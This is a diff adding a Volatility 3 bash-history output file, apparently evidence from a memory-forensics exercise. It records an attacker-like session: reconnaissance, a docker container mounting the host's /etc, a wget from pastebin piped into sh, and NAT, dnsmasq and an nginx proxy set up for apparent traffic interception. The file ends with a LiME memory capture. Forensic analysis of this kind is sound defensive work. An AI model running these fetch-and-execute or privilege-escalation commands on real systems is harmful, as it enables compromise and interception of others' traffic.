@@ -1,0 +1,33 @@
+Volatility 3 Framework 2.28.2
+
+PID	Process	CommandTime	Command
+
+13608	bash	2025-09-03 08:16:48.000000 UTC	id
+13608	bash	2025-09-03 08:16:52.000000 UTC	 
+13608	bash	2025-09-03 08:16:52.000000 UTC	cat /etc/os-release 
+13608	bash	2025-09-03 08:16:58.000000 UTC	uname -a
+13608	bash	2025-09-03 08:17:02.000000 UTC	ip a
+13608	bash	2025-09-03 08:17:04.000000 UTC	0
+13608	bash	2025-09-03 08:17:04.000000 UTC	ps aux
+13608	bash	2025-09-03 08:17:25.000000 UTC	docker run -v /etc/:/mnt -it alpine
+13608	bash	2025-09-03 08:18:11.000000 UTC	su jm
+22714	bash	2025-09-03 08:18:15.000000 UTC	poweroff
+22714	bash	2025-09-03 08:18:31.000000 UTC	id
+22714	bash	2025-09-03 08:18:40.000000 UTC	wget -q -O- https://pastebin.com/raw/hPEBtinX|sh
+22714	bash	2025-09-03 08:19:48.000000 UTC	nano /etc/sysctl.conf 
+22714	bash	2025-09-03 08:20:04.000000 UTC	sysctl --system
+22714	bash	2025-09-03 08:20:15.000000 UTC	iptables -A FORWARD -i ens224 -o ens192 -j ACCEPT
+22714	bash	2025-09-03 08:20:15.000000 UTC	iptables -A FORWARD -i ens192 -o ens224 -m state --state ESTABLISHED,RELATED -j ACCEPT
+22714	bash	2025-09-03 08:20:16.000000 UTC	iptables -t nat -A POSTROUTING -s 192.168.211.0/24 -o ens192 -j MASQUERADE
+22714	bash	2025-09-03 08:20:31.000000 UTC	apt install -y dnsmasq
+22714	bash	2025-09-03 08:20:50.000000 UTC	rm /etc/dnsmasq.conf 
+22714	bash	2025-09-03 08:20:56.000000 UTC	nano /etc/dnsmasq.conf
+22714	bash	2025-09-03 08:21:23.000000 UTC	systemctl enable --now dnsmasq 
+22714	bash	2025-09-03 08:21:30.000000 UTC	systemctl restart dnsmasq
+22714	bash	2025-09-03 08:21:38.000000 UTC	cd /tmp/
+22714	bash	2025-09-03 08:21:42.000000 UTC	nano default.conf
+22714	bash	2025-09-03 08:22:03.000000 UTC	docker run -d --name jm_proxy --network host -v $(pwd)/default.conf:/etc/nginx/conf.d/default.conf:ro nginx:alpine
+22714	bash	2025-09-03 08:22:17.000000 UTC	rm default.conf 
+22714	bash	2025-09-03 08:22:17.000000 UTC	/home/werni
+63461	bash	2025-09-03 08:26:26.000000 UTC	p멺
+63461	bash	2025-09-03 08:26:26.000000 UTC	sudo insmod /lime-5.10.0-35-amd64.ko "path=/tmp/memdump.mem format=lime"
